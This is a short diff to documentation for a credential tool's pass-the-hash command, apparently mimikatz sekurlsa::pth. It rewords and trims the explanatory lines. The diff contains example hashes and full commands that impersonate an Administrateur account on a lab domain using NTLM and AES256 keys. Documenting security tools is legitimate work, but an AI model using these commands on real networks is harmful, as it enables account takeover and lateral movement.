@@ -97,9 +97,8 @@ NTLM    : cc36cf7a8514893efccd332446158b1a
    \_ rc4_hmac_old_exp  OK
    \_ *Password replace -> null
 ```
-For a strict Kerberos key replace on Windows 8.1/2012r2:
+Also valid on Windows 8.1/2012r2:
 * `sekurlsa::pth /user:Administrateur /domain:chocolate.local /aes256:b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9`
-Or both, with `ntlm`:
 * `sekurlsa::pth /user:Administrateur /domain:chocolate.local /ntlm:cc36cf7a8514893efccd332446158b1a /aes256:b7268361386090314acce8d9367e55f55865e7ef8e670fbe4262d6c94098a9e9`
 
 **Remarks:**
